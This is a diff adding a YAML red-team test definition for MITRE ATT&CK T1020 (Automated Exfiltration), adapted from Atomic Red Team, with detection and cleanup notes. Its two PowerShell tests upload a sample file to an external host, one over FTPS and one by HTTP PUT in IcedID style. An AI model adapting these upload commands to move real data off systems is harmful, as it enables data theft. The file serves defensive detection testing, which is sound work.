@@ -1,0 +1,114 @@
+attack_technique: T1020
+display_name: Automated Exfiltration
+tactics:
+  - exfiltration
+description: Adversaries send collected data out automatically, by scheduled upload or as soon as it is gathered,
+  rather than by hand.
+defenses:
+  - Egress filtering and proxy inspection for uploads (PUT, FTP) to unknown destinations.
+  - Data loss prevention on outbound transfers.
+tests:
+  - id: 8012020c-b114-4ffe-9b96-4b032311ad21
+    name: File uploaded over FTPS
+    description: Writes a sample file and uploads it to an FTP server over an encrypted (FTPS) connection.
+    source:
+      type: art
+      art_guid: 5b380e96-b0ef-4072-8a8e-f194cb9eb9ac
+      art_name: Exfiltration via Encrypted FTP
+      changes: Uses FtpWebRequest with TLS (ART's Invoke-WebRequest does not do FTP uploads and its Get-Credential
+        call opens a prompt); the server has no default and the account comes from SIMTEST_FTP_USER and SIMTEST_FTP_PASSWORD;
+        success checks the server accepted the upload; cleanup deletes the local file.
+    platforms:
+      - windows
+    privilege: user
+    prevalence: common
+    safety:
+      risk: low
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: internet
+    input_arguments:
+      ftp_server:
+        description: FTP server (ftp://host). Required.
+        type: url
+        default: ''
+    dependencies:
+      - check: if ("#{ftp_server}" -and $env:SIMTEST_FTP_USER -and $env:SIMTEST_FTP_PASSWORD) { exit 0 } else { exit
+          1 }
+        shell: powershell
+        description: ftp_server is set and SIMTEST_FTP_USER and SIMTEST_FTP_PASSWORD hold the account
+    execute:
+      shell: powershell
+      command: |
+        New-Item -ItemType Directory -Force -Path "$env:TEMP\simtest-T1020-ftp" | Out-Null
+        $f = "$env:TEMP\simtest-T1020-ftp\T1020__FTP_sample.txt"
+        Set-Content -Path $f -Value "Sample data for exfiltration test"
+        $req = [System.Net.FtpWebRequest]::Create("#{ftp_server}/T1020__FTP_sample.txt")
+        $req.Method = [System.Net.WebRequestMethods+Ftp]::UploadFile
+        $req.EnableSsl = $true
+        $req.Credentials = New-Object System.Net.NetworkCredential($env:SIMTEST_FTP_USER, $env:SIMTEST_FTP_PASSWORD)
+        $bytes = [IO.File]::ReadAllBytes($f)
+        try { $s = $req.GetRequestStream(); $s.Write($bytes, 0, $bytes.Length); $s.Close(); $resp = $req.GetResponse(); Write-Output $resp.StatusDescription; $resp.Close() } catch { Write-Error $_; exit 1 }
+        exit 0
+    success_criteria: The FTPS server accepts the upload.
+    cleanup:
+      shell: powershell
+      command: |
+        Remove-Item "$env:TEMP\simtest-T1020-ftp" -Recurse -Force -ErrorAction SilentlyContinue
+      verify: if ((Test-Path "$env:TEMP\simtest-T1020-ftp")) { exit 1 } else { exit 0 }
+    analyst_notes:
+      triage: Scripts uploading files with HTTP PUT or FTP(S) to external hosts, especially on a schedule or straight
+        after file collection.
+      false_positives: Backup and sync tools upload automatically; check the destination and the process.
+    references:
+      - https://attack.mitre.org/techniques/T1020/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1020/T1020.yaml
+
+  - id: b5bfcdf0-944f-46d8-80fc-edb0c12315fd
+    name: File uploaded with HTTP PUT (IcedID style)
+    description: Writes a small file and uploads it with an HTTP PUT request, as IcedID exfiltrates data.
+    source:
+      type: art
+      art_guid: 9c780d3d-3a14-4278-8ee5-faaeb2ccfbe0
+      art_name: IcedID Botnet HTTP PUT
+      changes: The file goes to a private temp folder instead of C:\temp; success checks the server answered the PUT
+        (any HTTP status; the default, google.com, refuses it); cleanup is verified.
+    platforms:
+      - windows
+    privilege: user
+    prevalence: common
+    safety:
+      risk: low
+      prod_safe: true
+      destructive: false
+      av_trigger_likely: false
+      network_activity: internet
+    input_arguments:
+      domain:
+        description: URL to PUT the file to.
+        type: url
+        default: https://google.com
+    execute:
+      shell: powershell
+      command: |
+        New-Item -ItemType Directory -Force -Path "$env:TEMP\simtest-T1020" | Out-Null
+        $f = "$env:TEMP\simtest-T1020\T1020_exfilFile.txt"
+        Set-Content -Path $f -Value "SimTest IcedID Botnet Exfil Test"
+        try { $r = Invoke-WebRequest -Uri "#{domain}" -Method Put -ContentType "application/octet-stream" -InFile $f -UseBasicParsing -ErrorAction Stop; $code = [int]$r.StatusCode }
+        catch { if ($_.Exception.Response) { $code = [int]$_.Exception.Response.StatusCode } else { Write-Error "no answer: $($_.Exception.Message)"; exit 1 } }
+        Write-Output "server answered the PUT with HTTP $code"
+        exit 0
+    success_criteria: The server answers the PUT.
+    cleanup:
+      shell: powershell
+      command: |
+        Remove-Item "$env:TEMP\simtest-T1020" -Recurse -Force -ErrorAction SilentlyContinue
+      verify: if ((Test-Path "$env:TEMP\simtest-T1020")) { exit 1 } else { exit 0 }
+    analyst_notes:
+      triage: Scripts uploading files with HTTP PUT or FTP(S) to external hosts, especially on a schedule or straight
+        after file collection.
+      false_positives: Backup and sync tools upload automatically; check the destination and the process.
+    references:
+      - https://attack.mitre.org/techniques/T1020/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1020/T1020.yaml
